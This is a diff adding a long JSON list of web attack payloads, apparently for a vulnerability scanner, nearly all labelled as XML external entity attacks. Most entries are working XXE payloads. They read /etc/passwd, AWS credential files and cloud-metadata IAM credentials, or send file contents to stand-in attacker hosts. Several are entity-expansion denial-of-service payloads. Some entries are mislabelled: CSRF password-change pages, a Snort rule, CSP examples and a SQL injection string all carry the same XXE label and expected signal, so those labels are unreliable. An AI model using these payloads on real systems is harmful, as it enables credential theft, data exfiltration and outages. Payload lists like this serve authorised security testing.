@@ -88,5 +88,825 @@
     "encoding": "utf-16",
     "expected_signal": "parsed when server honors encoding declaration/BOM despite UTF-8-only inspection",
     "verify": "encode the payload UTF-16LE with BOM before sending; response contains root: marker"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE svg [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" width=\"200\" height=\"200\">\n  <image xlink:href=\"http://169.254.169.254/latest/meta-data/iam/security-credentials/admin-role\" width=\"200\" height=\"200\"/>\n  <text x=\"10\" y=\"20\">&xxe;</text>\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?>\n<!DOCTYPE lolz [\n  <!ENTITY lol \"lol\">\n  <!ENTITY lol2 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\">\n  <!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">\n  <!ENTITY lol4 \"&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;\">\n  <!ENTITY lol5 \"&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;\">\n  <!ENTITY lol6 \"&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;\">\n  <!ENTITY lol7 \"&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;\">\n  <!ENTITY lol8 \"&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;\">\n  <!ENTITY lol9 \"&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;\">\n]>\n<lolz>&lol9;</lolz>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE svg [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<svg xmlns=\"http://www.w3.org/2000/svg\">\n  <text>&xxe;</text>\n  <image href=\"http://internal-api:8080/admin/secrets\" />\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE config [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<config>\n  <name>malicious_config</name>\n  <value>&xxe;</value>\n</config>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE config [\n  <!ENTITY % file SYSTEM \"file:///etc/passwd\">\n  <!ENTITY % dtd SYSTEM \"http://attacker.com/evil.dtd\">\n  %dtd;\n  %send;\n]>\n<config>\n  <database>production</database>\n  <host>localhost</host>\n  <port>5432</port>\n</config>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!ENTITY % all \"<!ENTITY &#x25; send SYSTEM 'http://attacker.com/collect?data=%file;'>\">\n%all;",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<user>\n  <username>&xxe;</username>\n  <email>attacker@evil.com</email>\n</user>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///home/app/.aws/credentials\">\n]>\n<user>\n  <username>&xxe;</username>\n  <email>test@test.com</email>\n</user>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<user>\n  <username>&xxe;</username>\n  <email>test@test.com</email>\n</user>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE svg [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\">\n  <image xlink:href=\"http://internal-service:8080/admin/secrets\" />\n  <text>&xxe;</text>\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE order [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<order>\n  <orderId>12345</orderId>\n  <customer>&xxe;</customer>\n  <amount>99.99</amount>\n</order>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE order [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<order>\n  <orderId>12345</orderId>\n  <customer>&xxe;</customer>\n  <amount>99.99</amount>\n</order>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!-- Attacker hosts this on evil-site.com -->\n<!DOCTYPE html>\n<html>\n<body>\n  <h1>You won a prize! Click to claim.</h1>\n  <!-- Hidden form that auto-submits -->\n  <form id=\"csrf-form\" action=\"https://victim-site.com/api/change-password\" method=\"POST\" style=\"display:none;\">\n    <input type=\"hidden\" name=\"newPassword\" value=\"attacker-controlled-password123\" />\n  </form>\n  <script>\n    // Auto-submit when page loads\n    document.getElementById('csrf-form').submit();\n  </script>\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE config [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<config>\n  <server>&xxe;</server>\n  <port>5432</port>\n  <database>production</database>\n</config>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE config [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<config>\n  <server>&xxe;</server>\n  <port>5432</port>\n  <database>production</database>\n</config>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?>\n<!DOCTYPE lolz [\n  <!ENTITY lol \"lol\">\n  <!ENTITY lol2 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\">\n  <!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">\n  <!ENTITY lol4 \"&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;\">\n  <!ENTITY lol5 \"&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;\">\n]>\n<config><server>&lol5;</server></config>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE svg [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"100\" height=\"100\">\n  <text x=\"10\" y=\"50\">&xxe;</text>\n  <image xlink:href=\"http://internal-server:8080/admin/config\" />\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "alert http $EXTERNAL_NET any -> $HOME_NET any (\n    msg:\"Potential XXE SSRF Attempt - External Entity\";\n    flow:to_server,established;\n    content:\"<!ENTITY\";\n    nocase;\n    content:\"SYSTEM\";\n    nocase;\n    pcre:\"/<!ENTITY\\s+[^\\s]+\\s+SYSTEM\\s+[\\\"']?(http|file|gopher):/i\";\n    classtype:web-application-attack;\n    sid:1000001;\n    rev:1;\n)",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!-- LAB SAFE EXAMPLE: DO NOT USE IN PRODUCTION -->\n<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE root [\n    <!-- Demonstrates entity definition pointing to an internal resource -->\n    <!ENTITY % ssrf_entity SYSTEM \"http://internal-lab-target.local/admin\">\n    %ssrf_entity;\n]>\n<root>\n    <!-- Parser attempts to resolve %ssrf_entity, triggering SSRF -->\n    <data>&exfil;</data>\n</root>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE data [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<data>\n  <item>\n    <name>test</name>\n    <value>&xxe;</value>\n  </item>\n</data>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE request [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<request>\n  <name>&xxe;</name>\n  <email>attacker@evil.com</email>\n  <message>Hello</message>\n</request>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE request [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<request>\n  <name>&xxe;</name>\n  <email>attacker@evil.com</email>\n  <message>Stealing AWS credentials</message>\n</request>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE html>\n<html>\n<head><title>Free Prize!</title></head>\n<body onload=\"document.getElementById('csrfForm').submit();\">\n    <h1>Congratulations! Click to claim your prize...</h1>\n    <!-- Hidden form that changes victim's password -->\n    <form id=\"csrfForm\" action=\"https://target-app.com/change-password\" method=\"POST\" style=\"display:none;\">\n        <input type=\"hidden\" name=\"newPassword\" value=\"attackerPassword123!\" />\n        <input type=\"hidden\" name=\"confirmPassword\" value=\"attackerPassword123!\" />\n    </form>\n    <!-- Or force logout to disrupt service -->\n    <img src=\"https://target-app.com/logout\" style=\"display:none;\" />\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<user>\n  <username>&xxe;</username>\n</user>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"http://internal-server:8080/admin/secrets\">\n]>\n<user>\n  <username>&xxe;</username>\n</user>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/admin-role\">\n]>\n<data>&xxe;</data>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<root>\n  <item>\n    <name>&xxe;</name>\n    <value>test</value>\n  </item>\n</root>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"http://internal-server:8080/admin/config\">\n]>\n<root>\n  <item>\n    <name>&xxe;</name>\n    <value>test</value>\n  </item>\n</root>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!-- XXE SSRF payload -->\n<?xml version=\"1.0\"?>\n<!DOCTYPE svg [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/user-data\">\n]>\n<svg xmlns=\"http://www.w3.org/2000/svg\">\n  <text>&xxe;</text>\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///c:/windows/win.ini\">\n  <!ENTITY ssrf SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">\n]>\n<Types xmlns=\"http://schemas.openxmlformats.org/package/2006/content-types\">\n  <Default Extension=\"rels\" ContentType=\"application/vnd.openxmlformats-package.relationships+xml\"/>\n  <Default Extension=\"xml\" ContentType=\"application/xml\"/>\n  <Override PartName=\"/word/document.xml\" ContentType=\"&xxe;\"/>\n</Types>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!-- index.html - VULNERABLE CSP configuration -->\n<!DOCTYPE html>\n<html>\n<head>\n  <meta http-equiv=\"Content-Security-Policy\" content=\"\n    default-src 'self';\n    script-src 'self' 'unsafe-eval' https://*.googleapis.com https://*.gstatic.com;\n    style-src 'self' 'unsafe-inline';\n    connect-src 'self' https://api.example.com;\n  \">\n</head>\n<body>\n  <app-root></app-root>\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!-- index.html - SECURE CSP configuration -->\n<!DOCTYPE html>\n<html>\n<head>\n  <meta http-equiv=\"Content-Security-Policy\" content=\"\n    default-src 'none';\n    script-src 'self' 'nonce-RANDOM_NONCE_HERE';\n    style-src 'self' 'nonce-RANDOM_NONCE_HERE';\n    img-src 'self' https://trusted-images.example.com;\n    connect-src 'self' https://api.example.com;\n    font-src 'self';\n    base-uri 'self';\n    form-action 'self';\n    frame-ancestors 'none';\n    object-src 'none';\n    require-trusted-types-for 'script';\n  \">\n</head>\n<body>\n  <app-root></app-root>\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///var/www/html/config.php\">\n]>\n<order>\n  <customerName>' ; DROP TABLE orders; -- &xxe;</customerName>\n  <productId>123</productId>\n</order>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE message [\n    <!ENTITY % local_dtd SYSTEM \"file:///usr/share/xml/fontconfig/fonts.dtd\">\n    <!ENTITY % constant 'aaa)>\n            <!ENTITY &#x25; file SYSTEM \"file:///etc/passwd\">\n            <!ENTITY &#x25; eval \"<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///patt/&#x25;file;&#x27;>\">\n            &#x25;eval;\n            &#x25;error;\n            <!ELEMENT aa (bb'>\n    %local_dtd;\n]>\n<message>Text</message>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE replace [<!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=index.php\"> ]>\n<contacts>\n  <contact>\n    <name>Jean &xxe; Dupont</name>\n    <phone>00 11 22 33 44</phone>\n    <address>42 rue du CTF</address>\n    <zipcode>75000</zipcode>\n    <city>Paris</city>\n  </contact>\n</contacts>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"ISO-8859-1\"?>\n<!DOCTYPE foo [\n<!ELEMENT foo ANY >\n<!ENTITY % xxe SYSTEM \"php://filter/convert.base64-encode/resource=http://10.0.0.3\" >\n]>\n<foo>&xxe;</foo>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?>\n<!DOCTYPE cdl [<!ELEMENT cdl ANY ><!ENTITY % asd SYSTEM \"http://10.10.10.10:8000/xxe.dtd\">%asd;%c;]>\n<cdl>&rrr;</cdl>\n<workbook xmlns=\"http://schemas.openxmlformats.org/spreadsheetml/2006/main\" xmlns:r=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships\">",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?>\n<!DOCTYPE cdl [<!ELEMENT t ANY ><!ENTITY % asd SYSTEM \"http://10.10.10.10:8000/xxe.dtd\">%asd;%c;]>\n<sst xmlns=\"http://schemas.openxmlformats.org/spreadsheetml/2006/main\" count=\"10\" uniqueCount=\"10\"><si><t>&rrr;</t></si><si><t>testA2</t></si><si><t>testA3</t></si><si><t>testA4</t></si><si><t>testA5</t></si><si><t>testB1</t></si><si><t>testB2</t></si><si><t>testB3</t></si><si><t>testB4</t></si><si><t>testB5</t></si></sst>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!ENTITY % d SYSTEM \"file:///etc/passwd\">\n<!ENTITY % c \"<!ENTITY rrr SYSTEM 'ftp://10.10.10.10:2121/%d;'>\">",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE data [\n<!ENTITY a0 \"dos\" >\n<!ENTITY a1 \"&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;\">\n<!ENTITY a2 \"&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;\">\n<!ENTITY a3 \"&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;\">\n<!ENTITY a4 \"&a3;&a3;&a3;&a3;&a3;&a3;&a3;&a3;&a3;&a3;\">\n]>\n<data>&a4;</data>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" ?>\n<!DOCTYPE root [\n<!ENTITY % ext SYSTEM \"http://[ATTACKER.DOMAIN.TLD]/x\"> %ext;\n]>\n<r></r>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE root [<!ENTITY test SYSTEM 'http://[ATTACKER.DOMAIN.TLD]'>]>\n<root>&test;</root>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"ISO-8859-1\"?>\n<!DOCTYPE foo [\n<!ELEMENT foo ANY >\n<!ENTITY % xxe SYSTEM \"file:///etc/passwd\" >\n<!ENTITY callhome SYSTEM \"http://[ATTACKER.DOMAIN.TLD]/?%xxe;\">\n]\n>\n<foo>&callhome;</foo>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE root [\n    <!ENTITY % local_dtd SYSTEM \"file:///abcxyz/\">\n    %local_dtd;\n]>\n<root></root>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" standalone=\"yes\"?>\n<!DOCTYPE test [ <!ENTITY xxe SYSTEM \"file:///etc/hostname\" > ]>\n<svg width=\"128px\" height=\"128px\" xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" version=\"1.1\">\n   <text font-size=\"16\" x=\"0\" y=\"16\">&xxe;</text>\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" standalone=\"yes\"?>\n<!DOCTYPE svg [\n<!ELEMENT svg ANY >\n<!ENTITY % sp SYSTEM \"http://10.10.10.10:8080/xxe.xml\">\n%sp;\n%param1;\n]>\n<svg viewBox=\"0 0 200 200\" version=\"1.2\" xmlns=\"http://www.w3.org/2000/svg\" style=\"fill:red\">\n      <text x=\"15\" y=\"100\" style=\"fill:black\">XXE via SVG rasterization</text>\n      <rect x=\"0\" y=\"0\" rx=\"10\" ry=\"10\" width=\"200\" height=\"200\" style=\"fill:pink;opacity:0.7\"/>\n      <flowRoot font-size=\"15\">\n         <flowRegion>\n           <rect x=\"0\" y=\"0\" width=\"200\" height=\"200\" style=\"fill:red;opacity:0.3\"/>\n         </flowRegion>\n         <flowDiv>\n            <flowPara>&exfil;</flowPara>\n         </flowDiv>\n      </flowRoot>\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!ENTITY % data SYSTEM \"php://filter/convert.base64-encode/resource=/etc/hostname\">\n<!ENTITY % param1 \"<!ENTITY exfil SYSTEM 'ftp://10.10.10.10:2121/%data;'>\">",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
